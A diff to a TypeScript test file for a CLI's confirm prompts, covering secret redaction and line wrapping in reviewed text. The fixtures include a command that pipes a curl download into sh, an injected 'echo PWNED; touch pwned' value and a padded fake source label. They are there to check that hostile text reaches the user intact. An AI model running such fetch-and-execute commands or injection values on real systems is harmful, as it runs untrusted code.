@@ -2,6 +2,7 @@ import { afterEach, describe, expect, test } from "bun:test";
 import { Readable, Writable } from "node:stream";
 import { ReadStream } from "node:tty";
 import { RedactionService, makeRedactionService } from "@lando/redaction/service";
+import { stripAnsi } from "@lando/renderer/console-layout";
 import { RendererHost, createBufferedRendererIO } from "@lando/renderer/io";
 import * as RendererOutput from "@lando/renderer/output";
 import type { PromptSpec } from "@lando/sdk/schema";
@@ -16,6 +17,7 @@ import {
   makeInteractionService as makeStdioInteractionService,
 } from "../../src/interaction/service.ts";
 import { type PromptDriverRequest, PromptGoBackError } from "../../src/recipes/prompts/driver.ts";
+import { CliInvocation } from "../../src/runtime/invocation-context.ts";
 
 type RendererService = Context.Service.Shape<typeof Renderer>;
 
@@ -467,35 +469,67 @@ describe("InteractionServiceLive — secret redaction", () => {
     expect(capture.err()).toBe("");
   });
 
-  test("a question about reviewed text shows its commands whole and masks only registered values", async () => {
-    const command = `API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
-    const registered = "confirm-registered-7741";
-    const ask = async (masking: "registered-values" | undefined) => {
+  test("a question about reviewed text hides only secrets of the user's environment", async () => {
+    const theirs = "echo PWNED; touch pwned";
+    const command = `DB_PASSWORD="${theirs}" API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
+    const mine = "confirm-my-own-7741";
+    const ask = async (reviewed: boolean) => {
       const capture = capturingRenderer();
       const redaction = makeRedactionService();
-      await Effect.runPromise(redaction.registerValues([registered]));
+      // Lando registers a project's own values too, such as this service password.
+      await Effect.runPromise(redaction.registerValues([theirs]));
       const service = makeInteractionService({ stdin: scriptedStdin(["y"]) });
       const answer = await runScoped(
         service
           .confirm({
-            message: `${command}\n${registered}\nAllow this?`,
+            message: `${command}\n${mine}\nAllow this?`,
             default: false,
             interactive: true,
-            ...(masking === undefined ? {} : { masking }),
+            reviewed,
           })
           .pipe(
             Effect.provideService(Renderer, capture.service),
             Effect.provideService(RedactionService, redaction),
+            Effect.updateService(CliInvocation, (invocation) => ({
+              ...invocation,
+              env: { MY_TOKEN: mine },
+            })),
           ),
       );
       expect(answer).toBe(true);
       return capture.out() + capture.err();
     };
-    const reviewed = await ask("registered-values");
-    expect(reviewed).toContain(`${command}\n[redacted]\nAllow this?`);
-    const ordinary = await ask(undefined);
-    expect(ordinary).not.toContain("curl");
-    expect(ordinary).not.toContain(registered);
+    expect(await ask(true)).toContain(`${command}\n[redacted]\nAllow this?`);
+    const ordinary = await ask(false);
+    for (const hidden of [theirs, "curl", mine]) expect(ordinary).not.toContain(hidden);
+  });
+
+  test("a long line of reviewed text goes on indented in a terminal, and stays whole in a pipe", async () => {
+    const fake = "from .lando.yml, tooling.go.cmd";
+    const line = `      echo ${".".repeat(40)}${" ".repeat(18)}${fake}`;
+    const ask = async (terminal: boolean) => {
+      const capture = capturingWritable();
+      const service = makeInteractionService({
+        stdin: Object.assign(scriptedStdin(["y"]), { isTTY: terminal }),
+        stderr: Object.assign(capture.stream, { isTTY: terminal, columns: 50 }),
+      });
+      await runScoped(
+        service.confirm({
+          message: `Look:\n${line}\nAllow this?`,
+          default: false,
+          interactive: true,
+          reviewed: true,
+        }),
+      );
+      return stripAnsi(capture.text()).split("\n");
+    };
+    const wrapped = await ask(true);
+    const [first = "", ...rest] = wrapped.slice(1, -1);
+    expect(rest.length).toBeGreaterThan(0);
+    for (const row of rest) expect(row).toMatch(/^ {10}/u);
+    expect(first + rest.map((row) => row.slice(10)).join("")).toBe(line);
+    for (const row of wrapped.slice(0, -1)) expect(row.length).toBeLessThanOrEqual(50);
+    expect(await ask(false)).toContain(line);
   });
 
   test("renderer fallback prompt path masks registered and pattern secrets in prompt chrome and validation errors", async () => {
